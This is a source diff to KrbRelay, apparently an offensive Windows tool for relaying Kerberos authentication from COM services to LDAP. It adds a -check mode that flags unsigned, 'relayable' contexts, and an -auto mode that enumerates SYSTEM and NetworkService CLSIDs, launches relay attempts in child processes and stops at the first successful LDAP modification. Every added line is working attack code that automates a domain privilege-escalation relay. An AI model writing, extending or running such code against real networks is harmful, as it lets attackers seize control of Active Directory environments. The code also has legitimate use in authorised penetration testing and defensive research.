@@ -1,7 +1,6 @@
 ﻿using KrbRelay.Clients;
 using KrbRelay.Com;
 using Microsoft.Win32;
-using NetFwTypeLib;
 using SMBLibrary;
 using SMBLibrary.Client;
 using System;
@@ -161,6 +160,10 @@ namespace KrbRelay
         public static bool stopSpoofing = false;
         public static bool downgrade = false;
         public static bool ntlm = false;
+        public static bool checkOnly = false;
+        public static string autoList = null;
+        public static bool verbose = false;
+        public static bool showProgress = false;
         public static Dictionary<string, string> attacks = new Dictionary<string, string>();
         public static SMB2Client smbClient = new SMB2Client();
         public static HttpClientHandler handler = new HttpClientHandler();
@@ -207,6 +210,13 @@ namespace KrbRelay
                 ticket = apRep2;
                 Console.WriteLine("[*] apRep2: {0}", Helpers.ByteArrayToString(ticket));
             }
+
+            // -check: read the negotiated integrity flag and stop before relaying anything.
+            bool signed = (fContextReq & AcceptContextReqFlags.ReplayDetect) != 0;
+            Console.WriteLine(signed
+                ? "[-] fContextReq has ReplayDetect: signed context, LDAP write would fail (loser)"
+                : "[+] fContextReq lacks ReplayDetect: unsigned, relayable (WINNER)");
+            if (checkOnly) Environment.Exit(signed ? 2 : 0);
 
             string service = spn.Split('/').First();
             if (service.ToLower() == "ldap")
@@ -431,6 +441,11 @@ namespace KrbRelay
             Console.WriteLine("-ssl                      Use SSL transport");
             Console.WriteLine("-spn                      ServicePrincipalName for target service");
             Console.WriteLine("-clsid                    Service to be executed in");
+            Console.WriteLine("-check                    Only read the negotiated integrity (ReplayDetect) and exit before relaying");
+            Console.WriteLine("-auto                     Enumerate candidate CLSIDs, pick the first unsigned (relayable) one, then relay");
+            Console.WriteLine("-clsids <path>            With -auto, read CLSIDs from this file (one per line, '#' comments ok) instead of the registry");
+            Console.WriteLine("-v                        With -auto, show progress: which CLSID is being tested and its verdict");
+            Console.WriteLine("-verbose                  With -auto, mirror every child line (apReq/objref); implies -v");
             Console.WriteLine("-session                  ID for cross-session marshalling");
             Console.WriteLine("-port                     COM listener port");
             Console.WriteLine("-llmnr                    LLMNR poisoning");
@@ -438,12 +453,15 @@ namespace KrbRelay
 
         public static bool checkPort(int port, string name = "SYSTEM")
         {
-            INetFwMgr mgr = (INetFwMgr)Activator.CreateInstance(Type.GetTypeFromProgID("HNetCfg.FwMgr"));
+            // Late-bound to drop the Windows-only NetFwTypeLib COM reference, so the project also builds on
+            // Linux (mono). Identical behavior on Windows. NET_FW_IP_VERSION_ANY = 2, NET_FW_IP_PROTOCOL_TCP = 6.
+            dynamic mgr = Activator.CreateInstance(Type.GetTypeFromProgID("HNetCfg.FwMgr"));
             if (!mgr.LocalPolicy.CurrentProfile.FirewallEnabled)
             {
                 return true;
             }
-            mgr.IsPortAllowed(name, NET_FW_IP_VERSION_.NET_FW_IP_VERSION_ANY, port, "", NET_FW_IP_PROTOCOL_.NET_FW_IP_PROTOCOL_TCP, out object allowed, out object restricted);
+            object allowed, restricted;
+            mgr.IsPortAllowed(name, 2, port, "", 6, out allowed, out restricted);
             return (bool)allowed;
         }
 
@@ -466,6 +484,185 @@ namespace KrbRelay
             return -1;
         }
 
+        // -auto: enumerate service-backed CLSID candidates (SYSTEM/NetworkService, not disabled), same
+        // criteria as CLSIDCheck, straight from the registry. Starts nothing here.
+        static List<string> EnumCandidates()
+        {
+            var list = new List<string>();
+            using (var root = Microsoft.Win32.Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Classes\CLSID"))
+            {
+                if (root == null) return list;
+                foreach (var c in root.GetSubKeyNames())
+                {
+                    try
+                    {
+                        using (var ck = root.OpenSubKey(c))
+                        {
+                            var appid = ck == null ? null : ck.GetValue("AppID") as string;
+                            if (appid == null) continue;
+                            using (var ak = Microsoft.Win32.Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Classes\AppID\" + appid))
+                            {
+                                var svc = ak == null ? null : ak.GetValue("LocalService") as string;
+                                if (svc == null) continue;
+                                using (var sk = Microsoft.Win32.Registry.LocalMachine.OpenSubKey(@"SYSTEM\CurrentControlSet\Services\" + svc))
+                                {
+                                    if (sk == null) continue;
+                                    if ((int)(sk.GetValue("Start") ?? 4) == 4) continue;
+                                    var acct = (sk.GetValue("ObjectName") as string) ?? "";
+                                    if (acct.IndexOf("LocalSystem", StringComparison.OrdinalIgnoreCase) < 0 &&
+                                        acct.IndexOf("NetworkService", StringComparison.OrdinalIgnoreCase) < 0) continue;
+                                    list.Add(c.Trim('{', '}'));
+                                }
+                            }
+                        }
+                    }
+                    catch { }
+                }
+            }
+            return list;
+        }
+
+        // Build the child argv by stripping -auto and overriding -clsid for this attempt. We keep every other
+        // argument (attack options, -port, -spn, -ntlm, -llmnr, ...) so the child reproduces the same relay.
+        static string BuildChildArgs(string[] args, string clsid)
+        {
+            var kept = new List<string>();
+            bool hadClsid = false;
+            for (int i = 0; i < args.Length; i++)
+            {
+                string a = args[i];
+                string u = a.ToUpper();
+                if (u == "-AUTO" || u == "/AUTO") continue;
+                if (u == "-VERBOSE" || u == "/VERBOSE") continue;
+                if (u == "-V" || u == "/V") continue;
+                if (u == "-CLSIDS" || u == "/CLSIDS") { if (i + 1 < args.Length) i++; continue; }
+                if (u == "-CLSID" || u == "/CLSID")
+                {
+                    kept.Add("-clsid"); kept.Add(clsid);
+                    if (i + 1 < args.Length) i++; // skip old value
+                    hadClsid = true;
+                    continue;
+                }
+                kept.Add(a);
+            }
+            if (!hadClsid) { kept.Add("-clsid"); kept.Add(clsid); }
+            // Quote args that contain spaces so RunasCs-style single-string commandlines still parse cleanly.
+            var sb = new System.Text.StringBuilder();
+            foreach (var a in kept)
+            {
+                if (sb.Length > 0) sb.Append(' ');
+                if (a.IndexOf(' ') >= 0) { sb.Append('"').Append(a.Replace("\"", "\\\"")).Append('"'); }
+                else sb.Append(a);
+            }
+            return sb.ToString();
+        }
+
+        // Try each candidate as a full relay in a child process. One activation per service (no separate
+        // -check then relay, which would trigger the service twice and can make it fall back to NTLM). We
+        // detect success by looking for "ldap_modify: LDAP_SUCCESS" in the child's output, and we move on
+        // on any failure: signed context, invalid apReq (NTLM fallback), timeout, or just nothing happening.
+        // Read CLSIDs from a user-supplied file: one per line, '#' comments and blank lines ignored, braces
+        // tolerated. Lets you reuse CLSIDCheck -L output or a curated short list instead of the full registry.
+        static List<string> ReadCandidateList(string path)
+        {
+            var list = new List<string>();
+            foreach (var raw in System.IO.File.ReadAllLines(path))
+            {
+                var line = raw.Trim().TrimStart('{').TrimEnd('}');
+                int hash = line.IndexOf('#'); if (hash >= 0) line = line.Substring(0, hash).Trim();
+                if (line.Length == 0) continue;
+                Guid g; if (Guid.TryParse(line, out g)) list.Add(g.ToString());
+            }
+            return list;
+        }
+
+        static bool AutoRelay(string[] parentArgs)
+        {
+            string self = System.Diagnostics.Process.GetCurrentProcess().MainModule.FileName;
+            List<string> cands;
+            if (!string.IsNullOrEmpty(autoList))
+            {
+                try { cands = ReadCandidateList(autoList); }
+                catch (Exception e) { Console.WriteLine("[-] -clsids: cannot read {0}: {1}", autoList, e.Message); return false; }
+                Console.WriteLine("[*] -auto: {0} CLSIDs from {1}", cands.Count, autoList);
+            }
+            else
+            {
+                cands = EnumCandidates();
+                Console.WriteLine("[*] -auto: {0} candidate CLSIDs to try (registry)", cands.Count);
+            }
+            foreach (var cand in cands)
+            {
+                string childArgs = BuildChildArgs(parentArgs, cand);
+                if (showProgress) Console.WriteLine("[*] trying CLSID {0}", cand);
+                var psi = new System.Diagnostics.ProcessStartInfo(self, childArgs)
+                {
+                    UseShellExecute = false,
+                    RedirectStandardOutput = true,
+                    RedirectStandardError = true,
+                    CreateNoWindow = true
+                };
+                var sb = new System.Text.StringBuilder();
+                string verdict = null;
+                System.Diagnostics.Process proc = null;
+                try
+                {
+                    proc = new System.Diagnostics.Process { StartInfo = psi };
+                    var local = proc;
+                    proc.OutputDataReceived += (s, e) => {
+                        if (e.Data == null) return;
+                        sb.AppendLine(e.Data);
+                        if (verbose) Console.WriteLine("    {0}", e.Data);
+                        if (verdict != null) return;
+                        if (e.Data.Contains("ldap_modify: LDAP_SUCCESS")) verdict = "SUCCESS";
+                        else if (e.Data.Contains("ldap_modify: LDAP_ALREADY_EXISTS")) verdict = "SUCCESS";
+                        else if (e.Data.Contains("ldap_modify:")) verdict = "OPERATIONS_ERROR";
+                        else if (e.Data.Contains("invalid apReq")) verdict = "NTLM_FALLBACK";
+                        else if (e.Data.Contains("Ldap failed")) verdict = "SIGNED";
+                        else return;
+                        try { if (!local.HasExited) local.Kill(); } catch { }
+                    };
+                    proc.ErrorDataReceived += (s, e) => { };
+                    proc.Start();
+                    proc.BeginOutputReadLine();
+                    proc.BeginErrorReadLine();
+                    if (!proc.WaitForExit(10000))
+                    {
+                        try { proc.Kill(); } catch { }
+                        if (showProgress) Console.WriteLine("[~] {0}  timeout, moving on", cand);
+                        continue;
+                    }
+                }
+                catch (Exception e)
+                {
+                    if (showProgress) Console.WriteLine("[~] {0}  error: {1}", cand, e.Message);
+                    continue;
+                }
+                if (verdict == "SUCCESS")
+                {
+                    if (!verbose)
+                    {
+                        foreach (var line in sb.ToString().Split('\n'))
+                        {
+                            var l = line.TrimEnd('\r');
+                            if (l.Length == 0) continue;
+                            if (l.Contains("lacks ReplayDetect")
+                                || l.Contains("LDAP session established")
+                                || l.Contains("ldap_modify:"))
+                                Console.WriteLine("    {0}", l);
+                        }
+                    }
+                    bool already = sb.ToString().Contains("LDAP_ALREADY_EXISTS");
+                    Console.WriteLine(already
+                        ? "[+] {0}  LDAP_ALREADY_EXISTS (relay worked, change already applied), done"
+                        : "[+] {0}  LDAP_SUCCESS, done", cand);
+                    return true;
+                }
+                if (showProgress) Console.WriteLine("[-] {0}  {1}, next", cand, verdict ?? "no verdict");
+            }
+            return false;
+        }
+
         public static void Main(string[] args)
         {
             string clsid = "";
@@ -474,6 +671,7 @@ namespace KrbRelay
             string port = "12345";
             bool show_help = false;
             bool llmnr = false;
+            bool auto = false;
             Guid clsId_guid = new Guid();
 
             foreach (var entry in args.Select((value, index) => new { index, value }))
@@ -490,6 +688,32 @@ namespace KrbRelay
                     case "-DOWNGRADE":
                     case "/DOWNGRADE":
                         downgrade = true;
+                        break;
+
+                    case "-CHECK":
+                    case "/CHECK":
+                        checkOnly = true;
+                        break;
+
+                    case "-AUTO":
+                    case "/AUTO":
+                        auto = true;
+                        break;
+
+                    case "-CLSIDS":
+                    case "/CLSIDS":
+                        autoList = args[entry.index + 1];
+                        break;
+
+                    case "-VERBOSE":
+                    case "/VERBOSE":
+                        verbose = true;
+                        showProgress = true;
+                        break;
+
+                    case "-V":
+                    case "/V":
+                        showProgress = true;
                         break;
 
                     //
@@ -843,6 +1067,13 @@ namespace KrbRelay
             {
                 Console.WriteLine("Missing /spn: parameter");
                 Console.WriteLine("KrbRelay.exe -h for help");
+                return;
+            }
+
+            if (auto)
+            {
+                bool ok = AutoRelay(args);
+                if (!ok) Console.WriteLine("[-] -auto: no candidate succeeded");
                 return;
             }
 
